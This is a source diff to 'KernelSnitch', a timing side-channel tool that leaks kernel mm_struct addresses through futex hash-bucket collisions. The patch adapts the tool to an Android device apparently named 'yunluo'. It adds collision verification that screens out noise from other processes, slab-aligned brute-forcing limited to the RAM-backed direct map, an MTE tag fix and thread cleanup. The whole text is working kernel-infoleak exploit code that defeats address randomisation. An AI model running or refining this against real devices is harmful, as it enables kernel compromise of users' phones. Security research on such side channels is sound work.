@@ -135,12 +135,20 @@ static void *__do_increase(void *arg)
 static void __increase(struct kernelsnitch_shared_state *ks, size_t id, size_t amount)
 {
     pthread_t tid;
+    pthread_attr_t attr;
+    SYSCHK(pthread_attr_init(&attr));
+    /* Detached + small stack: these waiter threads live until cleanup wakes
+     * them; 4096-8192 of them with default 8MB stacks would eat the whole
+     * user address space when the pile is doubled for verification. */
+    SYSCHK(pthread_attr_setstacksize(&attr, 64 * 1024));
+    SYSCHK(pthread_attr_setdetachstate(&attr, PTHREAD_CREATE_DETACHED));
     for (size_t i = 0; i < amount; ++i) {
         struct inc_arg *inc_arg = calloc(1, sizeof(struct inc_arg));
         inc_arg->id = id;
         inc_arg->ks = ks;
-        SYSCHK(pthread_create(&tid, 0, __do_increase, (void *)inc_arg));
+        SYSCHK(pthread_create(&tid, &attr, __do_increase, (void *)inc_arg));
     }
+    pthread_attr_destroy(&attr);
     WAIT();
 }
 
@@ -200,12 +208,15 @@ static void *__mm_leak(void *arg)
     struct kernelsnitch_shared_state *ks = mm_leak_arg->ks;
     struct range *range = &mm_leak_arg->range;
     if (ks->verbose) pr_info("[% 3zd] start finding mm_struct [%016zx-%016zx]\n", range->id, range->start, range->end);
+    /* yunluo SLUB layout (verified against two leaked mm_struct addresses):
+     * order-3 slab (0x8000-aligned), object size 0x3c0, 34 objects/slab,
+     * objects at slab_base + k*0x3c0. */
     size_t mm_slab_sz = KS_PAGE_SIZE << ks->mm_slab_order;
     for (size_t coarse_addr = range->start; (coarse_addr < range->end) && !ks->found; coarse_addr += COARSE_SZ) {
         if ((coarse_addr % (1ULL << 40)) == 0)
             if (ks->verbose) pr_info("[% 3zd] [%016zx-%016llx]\n", range->id, coarse_addr, coarse_addr + (1ULL << 40));
-        for (size_t slab_addr = coarse_addr; (slab_addr < coarse_addr + COARSE_SZ) && !ks->found; slab_addr += mm_slab_sz) {
-            for (size_t mm_struct_candidate = slab_addr; (mm_struct_candidate < slab_addr + mm_slab_sz) && !ks->found; mm_struct_candidate += ks->mm_struct_sz) {
+        for (size_t slab_addr = coarse_addr; (slab_addr < coarse_addr + COARSE_SZ) && (slab_addr < range->end) && !ks->found; slab_addr += mm_slab_sz) {
+            for (size_t mm_struct_candidate = slab_addr; (mm_struct_candidate < slab_addr + mm_slab_sz) && (mm_struct_candidate < range->end) && !ks->found; mm_struct_candidate += ks->mm_struct_sz) {
 
                 size_t found_hash = 1;
                 if (!ks->mte_enabled) {
@@ -213,13 +224,15 @@ static void *__mm_leak(void *arg)
                     for (size_t i = 1; i < ks->collisions && found_hash; ++i)
                         found_hash = (futex_hash(ks->futex_addrs[0], mm_struct_candidate) == futex_hash(ks->futex_addrs[i], mm_struct_candidate));
                     if (found_hash) {
+                        if (ks->verbose)
+                            pr_info("found mm_struct %016zx\n", mm_struct_candidate);
                         ks->mm_struct = mm_struct_candidate;
                         ks->found = 1;
                         break;
                     }
                 } else {
                     // need to set the tag if mte is enabled
-                    for (size_t tag_candidate = 0; tag_candidate < 15 && !ks->found; ++tag_candidate) {
+                    for (size_t tag_candidate = 0; tag_candidate < 16 && !ks->found; ++tag_candidate) {
                         size_t __mm_struct_candidate = mm_struct_candidate & ~(0xfULL << 56);
                         __mm_struct_candidate |= (tag_candidate << 56);
                         found_hash = 1;
@@ -233,7 +246,7 @@ static void *__mm_leak(void *arg)
                             break;
                         }
                     }
-                } 
+                }
             }
         }
     }
@@ -303,36 +316,69 @@ void kernelsnitch_find_collisions(struct kernelsnitch_shared_state *ks)
 #ifndef KERNELSNITCH_THRESHOLD_MULT
 #define KERNELSNITCH_THRESHOLD_MULT 10
 #endif
+#define KS_VERIFY_CANDS 96
     size_t count = 0;
     size_t wanted;
     size_t futex_addr;
     size_t id;
+    size_t cand_addr[KS_VERIFY_CANDS];
+    size_t cand_t[KS_VERIFY_CANDS];
+    size_t cand_n = 0;
     ASSERT_pr((ks->state == KERNELSNITCH_INIT), "wrong state\n");
     ASSERT_pr((ks->collisions >= 2), "need at least one collision\n");
     wanted = ks->collisions - 1;
 
     size_t approx_time = MIN(__measure((size_t)&ks->futexes[0]), __measure((size_t)&ks->futexes[KS_PAGE_SIZE+8]));
+    if (ks->verbose) pr_info("approx_time %zu\n", approx_time);
 
     // piled-up hash bucket ID 128
     // here, I append 4096 futexes to this hash bucket creating a distinction between most other empty or lightly populated ones
     __increase(ks, ID, APPENDED_FUTEXES);
-    if (ks->verbose) pr_info("start finding collisisons\n");
+    /* Let the 4096 waiter threads actually enter futex_wait before timing. */
+    usleep(1000000);
+    approx_time = MIN(__measure((size_t)&ks->futexes[0]), __measure((size_t)&ks->futexes[KS_PAGE_SIZE+8]));
+    if (ks->verbose) pr_info("start finding collisisons (approx_time %zu)\n", approx_time);
 
-    // find futex user space address which collide with the piled-up hash bucket ID 128
+    /* find futex user space address which collide with the piled-up hash bucket ID 128 */
     ks->futex_addrs[0] = (size_t)&ks->inc_futex[ID];
     if (ks->verbose) pr_info("target    %016zx\n", ks->futex_addrs[0]);
-    for (size_t i = 2; i < ks->total_futexes && count < wanted; ++i) {
+
+    /* Phase 1: collect candidates that look slow with a 4096-waiter pile.
+     * On Android, buckets filled by other processes (system_server etc.)
+     * can also be slow, so slowness alone is not proof of a collision. */
+    for (size_t i = 2; i < ks->total_futexes && cand_n < KS_VERIFY_CANDS; ++i) {
         id = (i * KS_PAGE_SIZE) | (i * 8 % KS_PAGE_SIZE);
         if (id >= FUTEX_SZ)
             break;
         futex_addr = (size_t)&ks->futexes[id];
         ks->times[i] = __measure(futex_addr);
         if (ks->times[i] > (approx_time*KERNELSNITCH_THRESHOLD_MULT)) {
-            count++;
-            ks->futex_addrs[count] = futex_addr;
-            if (ks->verbose) pr_info("  %016zx\n", futex_addr);
+            cand_addr[cand_n] = futex_addr;
+            cand_t[cand_n] = ks->times[i];
+            if (ks->verbose) pr_info("  cand[%zu] %016zx t=%zu ratio=%zu\n",
+                                     cand_n, futex_addr, ks->times[i],
+                                     approx_time ? ks->times[i] / approx_time : 0);
+            cand_n++;
         }
     }
+
+    /* Phase 2: double the pile to 8192 waiters. A real collision hashes to
+     * the target bucket, so its latency grows with the chain; a bucket that
+     * only looks busy because of other processes does not grow. */
+    __increase(ks, ID, APPENDED_FUTEXES);
+    usleep(1000000);
+    for (size_t c = 0; c < cand_n && count < wanted; ++c) {
+        size_t t2 = __measure(cand_addr[c]);
+        int real = (t2 > cand_t[c] + cand_t[c] / 2);
+        if (ks->verbose) pr_info("  verify %016zx t1=%zu t2=%zu %s\n",
+                                 cand_addr[c], cand_t[c], t2,
+                                 real ? "ACCEPT" : "reject");
+        if (real) {
+            count++;
+            ks->futex_addrs[count] = cand_addr[c];
+        }
+    }
+
     if (wanted == count) {
         if (ks->verbose) pr_info("found %zd collisisons\n", count);
         ks->state = KERNELSNITCH_COLLISIONS_FOUND;
@@ -351,26 +397,64 @@ size_t kernelsnitch_found_collisions(struct kernelsnitch_shared_state *ks)
  * Brute-forcing phase, where it tests all mm_struct candidates and matches the hash collisions for this current candidate with the observed user space futex addresses
  * @arg ks: shared KernelSnitch state
  */
+static void __ks_bruteforce_once(struct kernelsnitch_shared_state *ks)
+{
+    /* Search only the mapped RAM part of the direct map (identity map):
+     * [IDENTITY_START, IDENTITY_START + RAM + slack). */
+    size_t lo = IDENTITY_START;
+    size_t hi = IDENTITY_END;
+    long pages = sysconf(_SC_PHYS_PAGES);
+    long psz = sysconf(_SC_PAGE_SIZE);
+    if (pages > 0 && psz > 0) {
+        size_t ram = (size_t)pages * (size_t)psz + (64ULL << 20);
+        if (ram >= (256ULL << 20) && lo + ram < hi)
+            hi = lo + ram;
+    }
+    /* Round the per-thread span up to a slab (order 3 = 0x8000) boundary so
+     * every range.start is 0x8000-aligned like the SLUB slab bases. */
+    size_t span = (((hi - lo) / ks->thread_cnt) + 0x7fff) & ~(size_t)0x7fff;
+    ks->identity_diff = span;
+    if (ks->verbose)
+        pr_info("bruteforce range [%016zx-%016zx] step=0x%zx span/thread=%zx\n",
+                lo, lo + span * ks->thread_cnt, (size_t)ks->mm_struct_sz, span);
+    for (size_t i = 0; i < ks->thread_cnt; ++i) {
+        struct mm_leak_arg *mm_leak_arg = (struct mm_leak_arg *)SYSCHK(calloc(1, sizeof(struct mm_leak_arg)));
+        mm_leak_arg->ks = ks;
+        mm_leak_arg->range.id = i;
+        mm_leak_arg->range.start = lo + span*i;
+        mm_leak_arg->range.end = lo + span*(i+1);
+        SYSCHK(pthread_create(&ks->tids[i], 0, __mm_leak, mm_leak_arg));
+    }
+    for (size_t i = 0; i < ks->thread_cnt; ++i)
+        pthread_join(ks->tids[i], 0);
+}
+
 void kernelsnitch_bruteforce(struct kernelsnitch_shared_state *ks)
 {
     ASSERT_pr((ks->state == KERNELSNITCH_COLLISIONS_FOUND), "wrong state\n");
     if (ks->verbose) pr_info("start bruteforcing\n");
     reset_cpu_pin();
 
-    for (size_t i = 0; i < ks->thread_cnt; ++i) {
-        struct mm_leak_arg *mm_leak_arg = (struct mm_leak_arg *)SYSCHK(calloc(1, sizeof(struct mm_leak_arg)));
-        mm_leak_arg->ks = ks;
-        mm_leak_arg->range.id = i;
-        mm_leak_arg->range.start = IDENTITY_START + ks->identity_diff*i;
-        mm_leak_arg->range.end = IDENTITY_START + ks->identity_diff*(i+1);
-        if ((mm_leak_arg->range.start % COARSE_SZ) != 0)
-            mm_leak_arg->range.start = (mm_leak_arg->range.start & ~(COARSE_SZ - 1));
-        if ((mm_leak_arg->range.end % COARSE_SZ )!= 0)
-            mm_leak_arg->range.end = ((mm_leak_arg->range.end & ~(COARSE_SZ - 1)) + COARSE_SZ);
-        SYSCHK(pthread_create(&ks->tids[i], 0, __mm_leak, mm_leak_arg));
+    __ks_bruteforce_once(ks);
+
+    /* Diagnostic: if the expected hash table size (256 * possible cpus)
+     * yields no candidate, retry the pure-math grid search with other
+     * power-of-two table sizes to detect a futex_hashsize mismatch. */
+    if (ks->mm_struct == (size_t)-1 && getenv("KS_HASH_DEBUG")) {
+        static const unsigned long tries[] = {256, 512, 1024, 4096, 8192, 16384, 32768};
+        unsigned long saved = futex_hashsize;
+        for (size_t ti = 0; ti < sizeof(tries)/sizeof(tries[0]); ti++) {
+            futex_hashsize = tries[ti];
+            ks->found = 0;
+            ks->mm_struct = (size_t)-1;
+            __ks_bruteforce_once(ks);
+            pr_info("KS_HASH_DEBUG hashsize=%lu found=%zu mm=%016zx\n",
+                    futex_hashsize, (size_t)ks->found, ks->mm_struct);
+            if (ks->mm_struct != (size_t)-1) break;
+        }
+        futex_hashsize = saved;
     }
-    for (size_t i = 0; i < ks->thread_cnt; ++i)
-        pthread_join(ks->tids[i], 0);
+
     ks->state = (ks->mm_struct == (size_t)-1) ? KERNELSNITCH_MM_NOT_FOUND : KERNELSNITCH_MM_FOUND;
 }
 
@@ -382,6 +466,12 @@ void kernelsnitch_bruteforce(struct kernelsnitch_shared_state *ks)
 size_t kernelsnitch_cleanup(struct kernelsnitch_shared_state *ks)
 {
     ASSERT_pr((ks->state == KERNELSNITCH_MM_FOUND || ks->state == KERNELSNITCH_MM_NOT_FOUND), "wrong state\n");
+    /* Wake the 4096 __do_increase waiter threads piled on inc_futex[128]
+     * so they exit (they are detached) and the hash bucket is clean before
+     * any retry runs a new collision measurement. */
+    __futex((unsigned int *)&ks->inc_futex[128], FUTEX_WAKE_PRIVATE,
+            0x7fffffff, NULL, NULL, 0);
+    usleep(100000);
     munmap((void *)ks->times, sizeof(size_t)*ks->total_futexes);
     ks->times = 0;
     munmap((void *)ks->tids, sizeof(pthread_t)*ks->thread_cnt);
